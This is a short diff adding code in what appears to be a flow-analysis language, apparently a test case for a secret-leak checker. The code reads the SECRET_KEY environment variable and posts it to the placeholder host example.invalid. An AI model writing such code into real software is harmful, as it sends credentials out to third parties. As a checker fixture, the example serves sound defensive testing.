@@ -1,0 +1,9 @@
+flow M { input: String = "x" -> p -> output<public, untrusted> }
+pattern p(s: String) -> String {
+  let t = { name: env("SECRET_KEY"), age: 1 }
+  let items = [t]
+  each i in items {
+    http_post("https://example.invalid/", i.name)
+  }
+  return "done"
+}
